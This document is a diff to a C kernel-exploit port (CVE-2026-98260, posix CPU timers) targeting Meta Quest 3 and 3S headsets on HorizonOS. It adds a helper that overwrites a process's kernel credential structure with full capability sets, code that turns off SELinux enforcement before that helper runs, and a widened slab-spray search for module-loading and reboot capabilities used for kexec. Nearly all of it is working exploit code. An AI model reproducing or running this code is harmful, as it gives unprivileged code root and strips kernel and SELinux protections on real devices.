@@ -1,0 +1,227 @@
+--- origin/rootbeer-lantern-timer_clean_488.c
++++ third_party/timer_clean_488.c
+@@ -1,5 +1,11 @@
+ /*
+  * SPDX-License-Identifier: MIT
++ *
++ * Original timer_clean.c: Jammantech / Rootbeer group (Rootbeer / Pisces-Lantern),
++ * MIT-licensed. This file is MIT-derived Rootbeer/Pisces code, NOT a clean-room
++ * reimplementation. Origin snapshot, SHA-256 and diff: THIRD-PARTY-NOTICES.md
++ * and third_party/diffs/. Our clean-room component is the separate cleanroot
++ * daemon (cleanroom/cleanroot.c), not this timer.
+  *
+  * CVE-2026-98260 - posix cpu timers: unprivileged uid-0 shell
+  * Port targets: Meta Quest 3 (eureka) and Quest 3S (panther), HorizonOS 2.10.0
+@@ -1944,12 +1950,92 @@
+     return 0;
+ }
+ 
++/*
++ * ------------------------------------------------------------------
++ * Deterministic capability fix (UAR)
++ * ------------------------------------------------------------------
++ *
++ * The old rb-tree cap phase had to guess a slab address whose low bits
++ * happened to include CAP_SYS_MODULE/CAP_SYS_BOOT.  The UAR helper
++ * (capfix_488, built from engine/tiramisu.c) instead performs 32-bit
++ * decrements directly on cred+0x28..0x48 and writes all five capability
++ * sets (including CapBnd) to 0x1ffffffffff.  It targets the cred of the
++ * child that this timer already woke up / zeroed, so no KASLR guess is
++ * involved on the cap side.  The legacy rb-tree scratch path below is
++ * kept only as an explicitly requested fallback (CLEANROOT_LEGACY_CAPS=1
++ * or argv "legacycaps") for old builds/diagnostics.
++ */
++static const char *capfix_helper_path(const char *argv0)
++{
++    static char path[512];
++    const char *env = getenv("CLEANROOT_CAPFIX");
++    char *slash;
++
++    if (env && env[0])
++        return env;
++    if (argv0 && argv0[0]) {
++        snprintf(path, sizeof(path), "%s", argv0);
++        slash = strrchr(path, '/');
++        if (slash) {
++            snprintf(slash + 1, sizeof(path) - (size_t)(slash + 1 - path),
++                     "capfix_488");
++            if (access(path, X_OK) == 0)
++                return path;
++        }
++    }
++    return "/data/local/tmp/cleanroom-root/capfix_488";
++}
++
++static int run_uar_capfix(const char *argv0, unsigned long long cred,
++                          pid_t pid, unsigned long long slide)
++{
++    const char *path = capfix_helper_path(argv0);
++    char a_cred[32], a_pid[32], a_slide[32];
++    pid_t p;
++    int st = 0;
++
++    snprintf(a_cred, sizeof(a_cred), "%llx", cred);
++    snprintf(a_pid, sizeof(a_pid), "%d", (int)pid);
++    snprintf(a_slide, sizeof(a_slide), "%llx", slide);
++    logf("[+] caps UAR: helper=%s cred=%#llx pid=%d slide=%#llx\n",
++         path, cred, (int)pid, slide);
++    if (access(path, X_OK) != 0) {
++        logf("[-] caps UAR: helper not executable: %s (%s)\n",
++             path, strerror(errno));
++        return -1;
++    }
++    p = fork();
++    if (p < 0) {
++        logf("[-] caps UAR: fork: %s\n", strerror(errno));
++        return -1;
++    }
++    if (p == 0) {
++        execl(path, path, "--capfix", a_cred, a_pid, a_slide,
++              (char *)NULL);
++        logf("[-] caps UAR: exec %s: %s\n", path, strerror(errno));
++        _exit(127);
++    }
++    if (waitpid(p, &st, 0) != p) {
++        logf("[-] caps UAR: waitpid: %s\n", strerror(errno));
++        return -1;
++    }
++    if (WIFEXITED(st)) {
++        int rc = WEXITSTATUS(st);
++
++        logf("[%c] caps UAR: helper exit=%d\n", rc == 0 ? '+' : '-', rc);
++        return rc;
++    }
++    logf("[-] caps UAR: helper killed by signal %d\n",
++         WIFSIGNALED(st) ? WTERMSIG(st) : 0);
++    return -1;
++}
++
+ static int worker_main(int argc, char **argv)
+ {
+     unsigned char *raw;
+     struct ev *evs;
+     int shell_mode = 0, leak_only = 0, ids_mode = 0, se_mode = 0, diag_mode = 0;
+-    int cred_only = 0, cap_mode = 0;
++    int cred_only = 0, cap_mode = 0, legacy_caps = 0;
+     /*
+      * This kernel's struct cred layout differs from a naive source-order
+      * assumption.  Verified from the syscall disassembly:
+@@ -2045,6 +2131,16 @@
+     for (int i = 1; i < argc; i++) {
+         if (!strcmp(argv[i], "rchild"))
+             g_rchild_opt = 1;
++        if (!strcmp(argv[i], "legacycaps"))
++            legacy_caps = 1;
++    }
++    {
++        const char *env = getenv("CLEANROOT_LEGACY_CAPS");
++
++        if (env && env[0] && strcmp(env, "0") != 0) {
++            legacy_caps = 1;
++            logf("[!] CLEANROOT_LEGACY_CAPS set: using legacy rb-tree cap fallback\n");
++        }
+     }
+     if (g_rchild_opt) {
+         logf("[-] refusing rchild: the rb_right store panics in "
+@@ -2283,6 +2379,39 @@
+         park_forever("no successful euid/egid plant");
+ 
+     if (cap_mode) {
++        if (!legacy_caps) {
++            int uar_rc;
++
++        if (!g_slide)
++            logf("[-] caps UAR: no KASLR slide; skipping helper\n");
++        else {
++            /*
++             * The clean-room capfix helper asks perf/tracefs for the 488
++             * tracepoint IDs.  Under SELinux enforcing those lookups are
++             * denied for the shell domain, so clear enforcing here first
++             * (the timer already owns this write); the helper itself does
++             * not touch SELinux.  The normal SELinux block below then sees
++             * enforce=0 / initialized=1 and is a no-op.
++             */
++            if (read_enforce() != 0) {
++                logf("[+] caps UAR: clearing SELinux enforcing before helper\n");
++                if (zero_selinux(raw, evs) == 0) {
++                    logf("[+] SELINUX_PERMISSIVE_OK (pre-UAR)\n");
++                    (void)restore_initialized(raw, evs);
++                }
++                logf("[+] selinux enforce now=%d\n", read_enforce());
++            }
++            uar_rc = run_uar_capfix(argv[0], R, C, g_slide);
++                dump_child_caps("after-uar", C);
++                logf("[%c] caps UAR %s (rc=%d)\n",
++                     uar_rc == 0 ? '+' : '-',
++                     uar_rc == 0 ? "OK" : "FAILED", uar_rc);
++                if (uar_rc != 0)
++                    logf("[-] caps UAR failed; continuing with limited caps "
++                         "(no legacy scratch retry in normal mode)\n");
++            }
++        } else {
++            logf("[!] caps LEGACY rb-tree scratch mode (non-standard fallback)\n");
+         unsigned long long saved_pc = g_plant_pc;
+         unsigned long long X = 0;
+         int sb_ok = 0, bset_ok = 0, inh_ok = 0, inh2_ok = 0;
+@@ -2352,8 +2481,12 @@
+             dump_child_caps("after-bset", C);
+         }
+ 
+-        /* (2) Acquire a held slab whose base carries bits 18, 19 and 21
+-         *     (CAP_SYS_CHROOT, CAP_SYS_PTRACE, CAP_SYS_ADMIN).  This scratch
++        /* (2) Acquire a held slab whose base carries bits 16, 18, 19, 21 and
++         *     22 (CAP_SYS_MODULE, CAP_SYS_CHROOT, CAP_SYS_PTRACE,
++         *     CAP_SYS_ADMIN, CAP_SYS_BOOT).  CAP_SYS_MODULE is needed for
++         *     insmod (quest-el1/kexec module), CAP_SYS_BOOT for quest-el1
++         *     (kexec_drv.c:142) — the old 18/19/21-only selection left both
++         *     to KASLR/slab luck.  This scratch
+          *     plant targets cred+40 and leaves a placeholder there; the value
+          *     is overwritten in (3).  The plant's slab stays queued in the
+          *     socket spray, so X remains mapped for later plants.  Successful
+@@ -2362,7 +2495,7 @@
+         int rchild_saved = g_rchild_opt;
+ 
+         g_rb_right = 0; /* scratch only needs a hit; keep the proven path */
+-        for (int a = 0; a < 48 && !inh_ok; a++) {
++        for (int a = 0; a < 256 && !inh_ok; a++) {
+             struct plant_res s;
+             unsigned long long base;
+ 
+@@ -2376,17 +2509,21 @@
+                 continue;
+             base = s.V & ~0x1fffULL;
+             logf("[+] caps scratch node=%#llx base=%#llx mask=%#llx "
+-                 "b18=%d b19=%d b21=%d\n",
++                 "b16=%d b18=%d b19=%d b21=%d b22=%d\n",
+                  s.V + NODE_OFF, base, base + 0x1fe7ULL,
+-                 (int)((base >> 18) & 1), (int)((base >> 19) & 1),
+-                 (int)((base >> 21) & 1));
++                 (int)((base >> 16) & 1), (int)((base >> 18) & 1),
++                 (int)((base >> 19) & 1), (int)((base >> 21) & 1),
++                 (int)((base >> 22) & 1));
+             /*
+-             * bit 18 = CAP_SYS_CHROOT, bit 21 = CAP_SYS_ADMIN (both are
+-             * required by mntns_install()), bit 19 = CAP_SYS_PTRACE
+-             * (magiskd reads /proc/<app>/cwd under hidepid=invisible).
++             * bit 16 = CAP_SYS_MODULE (insmod), bit 18 = CAP_SYS_CHROOT and
++             * bit 21 = CAP_SYS_ADMIN (both required by mntns_install()),
++             * bit 19 = CAP_SYS_PTRACE (magiskd reads /proc/<app>/cwd under
++             * hidepid=invisible), bit 22 = CAP_SYS_BOOT (quest-el1
++             * kexec_drv.c:142).  All five are mandatory for the handoff flow.
+              */
+-            if (((base >> 18) & 1ULL) && ((base >> 19) & 1ULL) &&
+-                ((base >> 21) & 1ULL)) {
++            if (((base >> 16) & 1ULL) && ((base >> 18) & 1ULL) &&
++                ((base >> 19) & 1ULL) && ((base >> 21) & 1ULL) &&
++                ((base >> 22) & 1ULL)) {
+                 X = base + 0x1fe7ULL;
+                 inh_ok = 1;
+             }
+@@ -2446,6 +2583,7 @@
+         logf("[+] caps setup sb=%d bset=%d scratch=%d inh=%d perm=%d "
+              "amb=%d X=%#llx\n",
+              sb_ok, bset_ok, inh_ok, inh2_ok, perm_ok, amb_ok, X);
++        }
+     }
+ 
+     /*
